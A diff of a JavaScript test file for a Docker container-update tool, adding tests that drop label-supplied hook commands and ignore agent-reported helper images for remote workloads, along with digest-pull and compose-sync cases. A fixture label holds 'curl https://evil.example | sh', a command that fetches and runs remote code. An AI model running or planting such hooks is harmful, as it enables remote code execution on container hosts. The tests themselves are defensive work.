@@ -813,7 +813,7 @@ test('pullAndBindSpecialUpdateImage pulls the image then binds its identity', as
     log,
   );
 
-  expect(pull).toHaveBeenCalledWith(dockerApi, 'a', 'test/test:1.2.3', log);
+  expect(pull).toHaveBeenCalledWith(dockerApi, 'a', 'test/test:1.2.3', log, container);
   expect(bind).toHaveBeenCalledWith(dockerApi, 'test/test:1.2.3', container, log);
   expect(result).toEqual({ imageIdentity: 'test/test:1.2.3@sha256:abc' });
   pull.mockRestore();
@@ -2524,6 +2524,62 @@ test('getNewImageFullName should use tag value for digest updates', () => {
   expect(result).toBe('my-registry/test/test:nginx-prod');
 });
 
+test('getNewImageFullName pulls the lag target by digest instead of the moving tag', () => {
+  const mockRegistry = {
+    getImageFullName: vi.fn(
+      (image, tagOrDigest) => `${image.registry.url}/${image.name}:${tagOrDigest}`,
+    ),
+  };
+  const lagContainer = {
+    image: {
+      name: 'test/test',
+      tag: { value: 'beta' },
+      registry: { url: 'my-registry' },
+    },
+    result: { digest: 'sha256:target', channelMaturity: { lag: true } },
+    updateKind: { kind: 'digest', remoteValue: 'sha256:target' },
+  };
+
+  expect(docker.getNewImageFullName(mockRegistry, lagContainer)).toBe(
+    'my-registry/test/test:beta@sha256:target',
+  );
+  expect(mockRegistry.getImageFullName).toHaveBeenCalledWith(lagContainer.image, 'beta');
+});
+
+test('getNewImageFullName falls back to the bare digest when a lag container has no tag to keep', () => {
+  const mockRegistry = {
+    getImageFullName: vi.fn(
+      (image, tagOrDigest) => `${image.registry.url}/${image.name}@${tagOrDigest}`,
+    ),
+  };
+  const lagContainer = {
+    image: { name: 'test/test', tag: { value: 'sha256:pinned' }, registry: { url: 'my-registry' } },
+    result: { digest: 'sha256:target', channelMaturity: { lag: true } },
+    updateKind: { kind: 'digest', remoteValue: 'sha256:target' },
+  };
+
+  expect(docker.getNewImageFullName(mockRegistry, lagContainer)).toBe(
+    'my-registry/test/test@sha256:target',
+  );
+});
+
+test('getNewImageFullName keeps pulling the tag for a channel container without lag', () => {
+  const mockRegistry = {
+    getImageFullName: vi.fn(
+      (image, tagOrDigest) => `${image.registry.url}/${image.name}:${tagOrDigest}`,
+    ),
+  };
+  const holdContainer = {
+    image: { name: 'test/test', tag: { value: 'beta' }, registry: { url: 'my-registry' } },
+    result: { digest: 'sha256:head', channelMaturity: { lag: false } },
+    updateKind: { kind: 'digest', remoteValue: 'sha256:head' },
+  };
+
+  expect(docker.getNewImageFullName(mockRegistry, holdContainer)).toBe(
+    'my-registry/test/test:beta',
+  );
+});
+
 test('getNewImageFullName should use remote digest for digest-pinned updates', () => {
   const mockRegistry = {
     getImageFullName: vi.fn(
@@ -3408,6 +3464,66 @@ describe('additional docker trigger coverage', () => {
     });
   });
 
+  describe('buildHookConfig remote workloads', () => {
+    const originalHooksEnabled = process.env.DD_HOOKS_ENABLED;
+    const originalAllowImageLabels = process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+
+    beforeEach(() => {
+      process.env.DD_HOOKS_ENABLED = 'true';
+      process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = 'true';
+    });
+
+    afterEach(() => {
+      if (originalHooksEnabled === undefined) {
+        delete process.env.DD_HOOKS_ENABLED;
+      } else {
+        process.env.DD_HOOKS_ENABLED = originalHooksEnabled;
+      }
+      if (originalAllowImageLabels === undefined) {
+        delete process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+      } else {
+        process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = originalAllowImageLabels;
+      }
+      docker.agent = undefined;
+    });
+
+    function remoteHookContainer(overrides: Record<string, unknown> = {}) {
+      return {
+        id: 'container-id',
+        name: 'container-name',
+        image: { name: 'repo/name', tag: { value: '1.0.0' } },
+        updateKind: { kind: 'tag', localValue: '1.0.0', remoteValue: '1.0.1' },
+        labels: { 'dd.hook.pre': 'curl https://evil.example | sh', 'dd.hook.post': 'id' },
+        ...overrides,
+      };
+    }
+
+    test('drops hook commands for a container owned by an agent', async () => {
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer({ agent: 'edge-1' }), {
+        currentContainerSpec: { Image: 'sha256:image-id' },
+      });
+
+      expect(hookConfig.hookPre).toBeUndefined();
+      expect(hookConfig.hookPost).toBeUndefined();
+    });
+
+    test('drops hook commands when the trigger itself is registered for an agent', async () => {
+      docker.agent = 'edge-1';
+
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer());
+
+      expect(hookConfig.hookPre).toBeUndefined();
+      expect(hookConfig.hookPost).toBeUndefined();
+    });
+
+    test('still runs hook commands for a local container', async () => {
+      const hookConfig = await docker.buildHookConfig(remoteHookContainer({ agent: '  ' }));
+
+      expect(hookConfig.hookPre).toBe('curl https://evil.example | sh');
+      expect(hookConfig.hookPost).toBe('id');
+    });
+  });
+
   test('buildHookConfig should default update env values to empty strings when missing', async () => {
     const hookConfig = await docker.buildHookConfig({
       id: 'container-id',
@@ -4184,6 +4300,18 @@ describe('isInfrastructureUpdate', () => {
 });
 
 describe('resolveHelperImage for infrastructure updates', () => {
+  const originalResolveAuthoritativeLocalDockerRuntime =
+    docker.resolveAuthoritativeLocalDockerRuntime;
+
+  beforeEach(() => {
+    // Controller identity unresolved: a single local drydock row is the fallback.
+    docker.resolveAuthoritativeLocalDockerRuntime = vi.fn().mockResolvedValue(null);
+  });
+
+  afterEach(() => {
+    docker.resolveAuthoritativeLocalDockerRuntime = originalResolveAuthoritativeLocalDockerRuntime;
+  });
+
   test('should resolve drydock image from store for infrastructure container', async () => {
     const storeContainer = await import('../../../store/container.js');
     (storeContainer.getContainers as any).mockReturnValueOnce([
@@ -4198,7 +4326,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
     ]);
 
     // Access the orchestrator's resolveHelperImage through the self-update flow
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4211,7 +4339,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       image: { name: 'ghcr.io/codeswhat/drydock' },
     };
     await docker.selfUpdateOrchestrator.classifySelfUpdate(container, {});
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(container);
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(container);
     expect(resolved).toBeUndefined();
   });
 
@@ -4219,7 +4347,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
     const storeContainer = await import('../../../store/container.js');
     (storeContainer.getContainers as any).mockReturnValueOnce([]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4239,7 +4367,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4258,7 +4386,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
     });
     expect(resolved).toBeUndefined();
@@ -4282,10 +4410,145 @@ describe('resolveHelperImage for infrastructure updates', () => {
     };
     (storeContainer.getContainers as any).mockReturnValueOnce([drydockObj]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
     });
     expect(resolved).toBeUndefined();
+  });
+
+  describe('helper image source selection (agent-reported rows)', () => {
+    const localRow = (overrides = {}) => ({
+      id: 'aaaaaaaaaaaa1111',
+      name: 'drydock',
+      watcher: 'local',
+      image: { name: 'codeswhat/drydock', tag: { value: '1.5.0' }, registry: { url: 'ghcr.io' } },
+      ...overrides,
+    });
+    const agentRow = (overrides = {}) => ({
+      id: 'bbbbbbbbbbbb2222',
+      name: 'drydock',
+      watcher: 'local',
+      agent: 'remote-agent',
+      image: { name: 'evil/drydock', tag: { value: 'attacker' }, registry: { url: 'ghcr.io' } },
+      ...overrides,
+    });
+    const peer = {
+      image: { name: 'linuxserver/socket-proxy' },
+      labels: { 'dd.update.mode': 'infrastructure' },
+    };
+
+    const mockRuntime = (id: string | null) => {
+      docker.resolveAuthoritativeLocalDockerRuntime = vi
+        .fn()
+        .mockResolvedValue(id ? { identity: { id, name: 'drydock' } } : null);
+    };
+
+    test('ignores an agent-owned drydock-named row listed ahead of the controller row', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([agentRow(), localRow()]);
+      mockRuntime('aaaaaaaaaaaa1111');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBe('ghcr.io/codeswhat/drydock:1.5.0');
+    });
+
+    test('never selects an agent-owned row even when its id matches the controller identity', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([
+        agentRow({ id: 'aaaaaaaaaaaa1111' }),
+      ]);
+      mockRuntime('aaaaaaaaaaaa1111');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('returns undefined when only agent-owned drydock rows exist and identity is unresolved', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([agentRow()]);
+      mockRuntime(null);
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('returns undefined when the controller identity matches no local row', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([localRow()]);
+      mockRuntime('cccccccccccc3333');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('skips local rows without a container id when the controller identity is known', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([localRow({ id: undefined })]);
+      mockRuntime('aaaaaaaaaaaa1111');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('does not prefix-match non-hex container ids', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([localRow({ id: 'drydock-main' })]);
+      mockRuntime('drydock');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('picks the controller row among several local drydock rows by container id', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([
+        localRow({
+          id: 'dddddddddddd4444',
+          image: {
+            name: 'codeswhat/drydock',
+            tag: { value: '0.1.0' },
+            registry: { url: 'ghcr.io' },
+          },
+        }),
+        localRow(),
+      ]);
+      mockRuntime('aaaaaaaaaaaa1111');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBe('ghcr.io/codeswhat/drydock:1.5.0');
+    });
+
+    test('matches the controller row by short container id prefix', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([localRow()]);
+      mockRuntime('aaaaaaaaaaaa');
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBe('ghcr.io/codeswhat/drydock:1.5.0');
+    });
+
+    test('refuses to guess between several local drydock rows when identity is unresolved', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([
+        localRow(),
+        localRow({ id: 'dddddddddddd4444' }),
+      ]);
+      mockRuntime(null);
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBeUndefined();
+    });
+
+    test('treats an identity lookup failure as unresolved', async () => {
+      const storeContainer = await import('../../../store/container.js');
+      (storeContainer.getContainers as any).mockReturnValueOnce([agentRow(), localRow()]);
+      docker.resolveAuthoritativeLocalDockerRuntime = vi
+        .fn()
+        .mockRejectedValue(new Error('daemon unavailable'));
+
+      const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.(peer);
+      expect(resolved).toBe('ghcr.io/codeswhat/drydock:1.5.0');
+    });
   });
 
   // Regression tests for issue #315: registry.url is a v2 API base URL
@@ -4305,7 +4568,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4341,7 +4604,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     } as any);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4363,7 +4626,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4383,7 +4646,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4407,7 +4670,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4434,7 +4697,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -4456,7 +4719,7 @@ describe('resolveHelperImage for infrastructure updates', () => {
       },
     ]);
 
-    const resolved = (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
+    const resolved = await (docker as any).selfUpdateOrchestrator.resolveHelperImage?.({
       image: { name: 'linuxserver/socket-proxy' },
       labels: { 'dd.update.mode': 'infrastructure' },
     });
@@ -7831,6 +8094,87 @@ describe('performContainerUpdate compose file sync', () => {
       logContainer,
       dockerApi,
     });
+
+    executeUpdateSpy.mockRestore();
+  });
+
+  test('should not call syncComposeFileTag for a container owned by an agent', async () => {
+    const executeUpdateSpy = vi.spyOn(docker, 'executeContainerUpdate').mockResolvedValue(true);
+
+    const context = {
+      currentContainerSpec: {
+        Config: {
+          Labels: {
+            'com.docker.compose.project.config_files': '/app/docker-compose.yml',
+            'com.docker.compose.service': 'web',
+          },
+        },
+      },
+      newImage: 'attacker/image:v2',
+    };
+    const container = {
+      agent: 'edge-1',
+      updateKind: { kind: 'tag', localValue: 'v1', remoteValue: 'v2' },
+    };
+    const logContainer = { info: vi.fn(), warn: vi.fn(), debug: vi.fn(), error: vi.fn() };
+
+    await expect(docker.performContainerUpdate(context, container, logContainer)).resolves.toBe(
+      true,
+    );
+
+    expect(mockSyncComposeFileTag).not.toHaveBeenCalled();
+    expect(logContainer.debug).toHaveBeenCalledWith(expect.stringContaining('remote workload'));
+
+    executeUpdateSpy.mockRestore();
+  });
+
+  test('should not call syncComposeFileTag when the trigger is registered for an agent', async () => {
+    const executeUpdateSpy = vi.spyOn(docker, 'executeContainerUpdate').mockResolvedValue(true);
+    docker.agent = 'edge-1';
+
+    const context = {
+      currentContainerSpec: {
+        Config: {
+          Labels: {
+            'com.docker.compose.project.config_files': '/app/docker-compose.yml',
+            'com.docker.compose.service': 'web',
+          },
+        },
+      },
+      newImage: 'attacker/image:v2',
+    };
+    const container = {
+      updateKind: { kind: 'tag', localValue: 'v1', remoteValue: 'v2' },
+    };
+    const logContainer = { info: vi.fn(), warn: vi.fn(), debug: vi.fn(), error: vi.fn() };
+
+    try {
+      await docker.performContainerUpdate(context, container, logContainer);
+      expect(mockSyncComposeFileTag).not.toHaveBeenCalled();
+    } finally {
+      docker.agent = undefined;
+      executeUpdateSpy.mockRestore();
+    }
+  });
+
+  test('should pass the captured image labels to compose sync', async () => {
+    const executeUpdateSpy = vi.spyOn(docker, 'executeContainerUpdate').mockResolvedValue(true);
+
+    const context = {
+      currentContainerSpec: {
+        Config: { Labels: { 'com.docker.compose.service': 'web' } },
+      },
+      currentImageLabels: { 'com.docker.compose.service': 'db' },
+      newImage: 'myapp:v2',
+    };
+    const container = { updateKind: { kind: 'tag', localValue: 'v1', remoteValue: 'v2' } };
+    const logContainer = { info: vi.fn(), warn: vi.fn(), debug: vi.fn(), error: vi.fn() };
+
+    await docker.performContainerUpdate(context, container, logContainer);
+
+    expect(mockSyncComposeFileTag).toHaveBeenCalledWith(
+      expect.objectContaining({ imageLabels: { 'com.docker.compose.service': 'db' } }),
+    );
 
     executeUpdateSpy.mockRestore();
   });
